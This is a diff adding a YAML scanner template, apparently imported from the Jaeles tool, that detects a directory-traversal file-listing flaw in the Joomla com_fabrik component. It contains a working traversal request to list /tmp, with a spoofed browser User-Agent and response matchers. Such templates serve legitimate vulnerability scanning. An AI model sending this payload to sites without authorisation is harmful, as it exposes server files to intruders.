@@ -1,0 +1,29 @@
+id: jaeles-joomla-lfi-comfabrik-01
+name: Joomla LFI comfabrik 01
+severity: high
+tags:
+- common
+- lfi
+- jaeles
+references:
+- https://www.exploit-db.com/exploits/48263
+info:
+  imported-from: jaeles
+requests:
+- method: GET
+  path:
+  - /index.php?option=com_fabrik&task=plugin.pluginAjax&plugin=image&g=element&method=onAjax_files&folder=../../../../../../../../../../../../../../../tmp/
+  headers:
+    User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64; rv:55.0) Gecko/20100101 Firefox/55
+  redirects: false
+  matchers-condition: and
+  matchers:
+  - type: status
+    status:
+    - 200
+  - type: dsl
+    dsl:
+    - (contains(header, "[{\"value\"") || contains(body, "[{\"value\""))
+  - type: dsl
+    dsl:
+    - (contains(header, "\"disable\":false") || contains(body, "\"disable\":false"))
